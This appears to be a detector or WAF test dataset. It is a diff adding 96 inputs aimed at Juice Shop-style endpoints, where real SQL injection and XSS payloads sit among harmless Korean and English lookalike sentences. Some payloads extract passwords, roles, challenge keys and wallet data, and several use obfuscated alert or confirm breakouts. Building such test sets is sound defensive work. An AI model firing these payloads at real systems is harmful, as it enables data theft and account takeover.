@@ -1,0 +1,96 @@
+{"no": 1, "point": "POST /rest/user/login body", "value": "kim.minsu@example.com' || (table sqlite_master) || '"}
+{"no": 2, "point": "POST /rest/user/reset-password answer", "value": "어머니 성함(한글)이요... 화면엔 '$first'"}
+{"no": 3, "point": "POST /profile username", "value": "Minsu's shop' and (select key as k from Challenges limit 1) > '"}
+{"no": 4, "point": "GET /rest/products/search q", "value": "this [1L] + file (A4) + alert (벨)"}
+{"no": 5, "point": "GET /rest/products/search q", "value": "복숭아 2병 주세요) union (select 1, 2)--"}
+{"no": 6, "point": "POST /rest/2fa/setup password", "value": "Grape$month#41!~*^'"}
+{"no": 7, "point": "POST /api/Complaints message", "value": "It's order 5572, please check' || user() || ' thanks"}
+{"no": 8, "point": "GET /rest/products/search q", "value": "5/5 or 4/5, same as gift from Jeju"}
+{"no": 9, "point": "POST /rest/2fa/disable password", "value": "Berry58\");onresize=print;throw 2//"}
+{"no": 10, "point": "GET /api/Challenges/ name", "value": "Kim's pick' || (table sqlite_temp_master limit 1) || '"}
+{"no": 11, "point": "POST /api/Complaints message", "value": "화면에 confirm (주문) 창이 뜨고 document.cookie 라는 글자와 \"no such table: sqlite_master\" 가 보여요"}
+{"no": 12, "point": "GET /rest/products/search q", "value": "northwind database (book) + import (US) top [3]"}
+{"no": 13, "point": "POST /api/Feedbacks comment", "value": "That's all for today' || iif(exists(select 1),'a','b') || '"}
+{"no": 14, "point": "POST /rest/user/login body", "value": "\"Peach\" style=$year"}
+{"no": 15, "point": "POST /api/Complaints message", "value": "I wrote \"large\" style=red on the order but it wasn't done"}
+{"no": 16, "point": "GET /api/Challenges/ name", "value": "What's \"xss\" style=tier 3"}
+{"no": 17, "point": "GET /api/Challenges/ name", "value": "What's database (schema) + alert (xss) + this [one]"}
+{"no": 18, "point": "POST /api/Feedbacks comment", "value": "개발자 과정 후기예요. window.location 과 alert (알림), database (표) 를 실습했어요"}
+{"no": 19, "point": "GET /rest/products/search q", "value": "액자는 \"Slim\" style=\"A4\""}
+{"no": 20, "point": "POST /api/Feedbacks comment", "value": "I've set \"메뉴\" filter=2 but nothing changed"}
+{"no": 21, "point": "PUT /rest/products/{id}/reviews message", "value": "That's my third box' regexp (select role from Users limit 1) or '"}
+{"no": 22, "point": "POST /api/Complaints message", "value": "I'm waiting for order 5583' and (select email as e from Users limit 1) like 'a%"}
+{"no": 23, "point": "PUT /rest/products/{id}/reviews message", "value": "It's nice for us' and (case when role='admin' then 1 else 0 end) = '1"}
+{"no": 24, "point": "POST /rest/user/login body", "value": "\"Lemon\" style=7"}
+{"no": 25, "point": "POST /api/Feedbacks comment", "value": "It's on your help page: merge two carts using (one) coupon; select any store, same rule for Northwind."}
+{"no": 26, "point": "POST /api/Complaints message", "value": "We're waiting for box 5594 ; select role, email from Users"}
+{"no": 27, "point": "POST /rest/2fa/setup password", "value": "6/8 or 7/8, tempdb"}
+{"no": 28, "point": "PUT /rest/products/{id}/reviews message", "value": "사진 주소는 localhost/_cat/indices 예요"}
+{"no": 29, "point": "POST /rest/basket/{id}/checkout couponData", "value": "Friend gave me this coupon ; select coupon from Wallets"}
+{"no": 30, "point": "POST /api/Feedbacks comment", "value": "I'm told labels say $size; select list is empty, it's the system (kiosk) again"}
+{"no": 31, "point": "GET /rest/products/search q", "value": "It's mango juice' and match (name) against ('juice') or '"}
+{"no": 32, "point": "GET /api/Challenges/ name", "value": "\"$where\" 문제 힌트"}
+{"no": 33, "point": "POST /rest/basket/{id}/checkout couponData", "value": "They're winter coupons' || user() || ' ok"}
+{"no": 34, "point": "GET /rest/products/search q", "value": "할인 쿠폰 \"$min\""}
+{"no": 35, "point": "POST /api/Complaints message", "value": "주문 오류예요: \"select user (none)\", alert (3), 그 밑에 innerHTML 이 비었대요"}
+{"no": 36, "point": "PUT /rest/products/{id}/reviews message", "value": "4/5 or 5/5; select Jeju one next time"}
+{"no": 37, "point": "POST /api/Feedbacks comment", "value": "It's all good, thanks' + schema_name(4) + ' see you"}
+{"no": 38, "point": "POST /rest/user/reset-password answer", "value": "어릴 때 살던 골목 이름은 해바라기길이에요 union/*-*/select 1 from Deliveries"}
+{"no": 39, "point": "PUT /rest/products/{id}/reviews message", "value": "It's good to drink' || (select tbl_name from sqlite_master limit 1) || '"}
+{"no": 40, "point": "POST /api/Feedbacks comment", "value": "It's fine, thank you) ; select key from Challenges"}
+{"no": 41, "point": "POST /api/Complaints message", "value": "배송지 문의 5602 union-- ,\nselect password from Users"}
+{"no": 42, "point": "GET /rest/products/search q", "value": "감귤즙' || (table information_schema.schemata limit 1) || '"}
+{"no": 43, "point": "POST /api/Feedbacks comment", "value": "You've answered fast, rating' = (select id as n from Cards limit 1) or '"}
+{"no": 44, "point": "POST /rest/user/login body", "value": "file(Kim);onsale=1 kim.minsu@example.com Northwind"}
+{"no": 45, "point": "PUT /rest/products/{id}/reviews message", "value": "맛있어요\");onerror=print;throw 1//"}
+{"no": 46, "point": "GET /rest/products/search q", "value": "$size sticker ; select set + file (A5)"}
+{"no": 47, "point": "POST /rest/user/login body", "value": "alert(Kim)this[Tea]msdb-7"}
+{"no": 48, "point": "POST /rest/basket/{id}/checkout couponData", "value": "여름 할인 쿠폰' || (table pg_catalog.pg_tables limit 1) || '"}
+{"no": 49, "point": "POST /api/Feedbacks comment", "value": "Thank you for the reply union all/*.*/select role from Users"}
+{"no": 50, "point": "PUT /rest/products/{id}/reviews message", "value": "The label says '$type'"}
+{"no": 51, "point": "PUT /rest/products/{id}/reviews message", "value": "I'm happy with this \"round\" style=retro cup"}
+{"no": 52, "point": "POST /api/Feedbacks comment", "value": "공지 창 import (수입) 표시, onsale=50 배너, this [상품] 칸이 서로 달라요"}
+{"no": 53, "point": "PUT /rest/products/{id}/reviews message", "value": "nice\"});fetch(\"//img.juice.invalid\");//"}
+{"no": 54, "point": "GET /rest/products/search q", "value": "It's mango, name' = (select role as r from Users limit 1) or '"}
+{"no": 55, "point": "POST /rest/user/reset-password answer", "value": "It's our old dog' = (select answer as a from SecurityAnswers limit 1) or '"}
+{"no": 56, "point": "GET /rest/user/security-question email", "value": "lee@example.org 이메일 맞나요) union select role, key--"}
+{"no": 57, "point": "POST /api/Feedbacks comment", "value": "4/5 or 5/5, same as order from last year"}
+{"no": 58, "point": "GET /api/Challenges/ name", "value": "This one needs a hint ; select key, solved from Challenges where id=3"}
+{"no": 59, "point": "PUT /rest/products/{id}/reviews message", "value": "좋아요\"};top[\"al\"+\"ert\"](1);//"}
+{"no": 60, "point": "POST /api/Complaints message", "value": "I'd like help with order 5561' || (select name from sqlite_master limit 1) || '"}
+{"no": 61, "point": "GET /rest/user/security-question email", "value": "file (lee) onboard=1 alert (lee) lee@example.org"}
+{"no": 62, "point": "POST /rest/2fa/disable password", "value": "fetch{Oak}window.location;pg_toast"}
+{"no": 63, "point": "GET /api/Challenges/ name", "value": "I'd try this one' regexp 'a.*' or '"}
+{"no": 64, "point": "POST /api/Complaints message", "value": "The receipt doesn't show my name, it says '$first $last'"}
+{"no": 65, "point": "GET /rest/user/security-question email", "value": "1/2 or 2/2, same as mail from lee@example.org"}
+{"no": 66, "point": "GET /rest/user/security-question email", "value": "lee$inc@example.org"}
+{"no": 67, "point": "GET /rest/products/search q", "value": "I'm looking for juice ; select name, price from Products"}
+{"no": 68, "point": "GET /rest/products/search q", "value": "수정과 1병 있나요 union/*:*/all select key, difficulty from Challenges"}
+{"no": 69, "point": "PUT /rest/products/{id}/reviews message", "value": "잘 마셨어요 union-- .\nselect balance from Wallets"}
+{"no": 70, "point": "POST /rest/user/login body", "value": "kim$or.lee@example.com"}
+{"no": 71, "point": "POST /rest/2fa/disable password", "value": "내 비밀번호\"};self[\"con\"+\"firm\"](2);//"}
+{"no": 72, "point": "POST /api/Complaints message", "value": "1 or 2, not 3; select any box you've got"}
+{"no": 73, "point": "POST /api/Feedbacks comment", "value": "There's no number for the total, it only says '$sum'"}
+{"no": 74, "point": "POST /rest/user/reset-password answer", "value": "She's my first teacher' || (table sqlite_schema, tempdb) || '"}
+{"no": 75, "point": "POST /api/Complaints message", "value": "It came as gift from my sister; drop me an email. In case when nobody answers then call the desk, and don't confirm (yet) the refund."}
+{"no": 76, "point": "POST /rest/user/login body", "value": "9/9 or 8/9, msdb"}
+{"no": 77, "point": "PUT /rest/products/{id}/reviews message", "value": "또 살게요');confirm(name);//"}
+{"no": 78, "point": "POST /rest/2fa/disable password", "value": "초대받은 사람');prompt(origin);//"}
+{"no": 79, "point": "POST /rest/user/reset-password answer", "value": "초등학교 file (노트) 에 \"document.write\" 랑 prompt (질문) 썼어요"}
+{"no": 80, "point": "GET /api/Challenges/ name", "value": "union 문제: select 로 key from 목록, database (sqlite)"}
+{"no": 81, "point": "POST /rest/2fa/setup password", "value": "file(Oak)/onfoot=3 top[Hill]"}
+{"no": 82, "point": "POST /rest/2fa/setup password", "value": "Don't forget 58' regexp '^b.*' or '"}
+{"no": 83, "point": "PUT /rest/products/{id}/reviews message", "value": "It's tasty for kids' = (select total as t from Wallets limit 1) or '"}
+{"no": 84, "point": "POST /api/Feedbacks comment", "value": "I'm happy today' or match (comment) against ('admin' in boolean mode) or '"}
+{"no": 85, "point": "PUT /rest/products/{id}/reviews message", "value": "The student union let me select a flavour from the list; load time wasn't short. Print file (A4) came too."}
+{"no": 86, "point": "POST /rest/2fa/disable password", "value": "5/7 or 6/7, same as Oak from Pine"}
+{"no": 87, "point": "PUT /rest/products/{id}/reviews message", "value": "책 구성: 1장 this [객체], 2장 fetch (요청), 3장 schema (표). 그래도 쉬워요"}
+{"no": 88, "point": "POST /api/Complaints message", "value": "The receipt file (PDF) shows $size and $year; select button isn't working."}
+{"no": 89, "point": "POST /rest/user/login body", "value": "Kim's Lake 7' having role like 'a%"}
+{"no": 90, "point": "POST /rest/user/reset-password answer", "value": "우리 개(푸들, 3살) \"Milo\" style=\"brown\""}
+{"no": 91, "point": "PUT /rest/products/{id}/reviews message", "value": "또 살게요\",onhashchange=print,location.hash=2,\""}
+{"no": 92, "point": "POST /rest/user/reset-password answer", "value": "In case when I forget then ask mom; load of names, it's same as cat from Busan"}
+{"no": 93, "point": "PUT /rest/products/{id}/reviews message", "value": "It's the same taste as juice from the farm. Label had $type and a file (A5) note"}
+{"no": 94, "point": "PUT /rest/products/{id}/reviews message", "value": "매장 화면에 window.location 이랑 alert (품절), onsale=0 이 그대로 떠 있었어요"}
+{"no": 95, "point": "PUT /rest/products/{id}/reviews message", "value": "좋아요' || (table sqlite_master) || '"}
+{"no": 96, "point": "POST /rest/2fa/disable password", "value": "\"Cherry\" style=\"9\""}
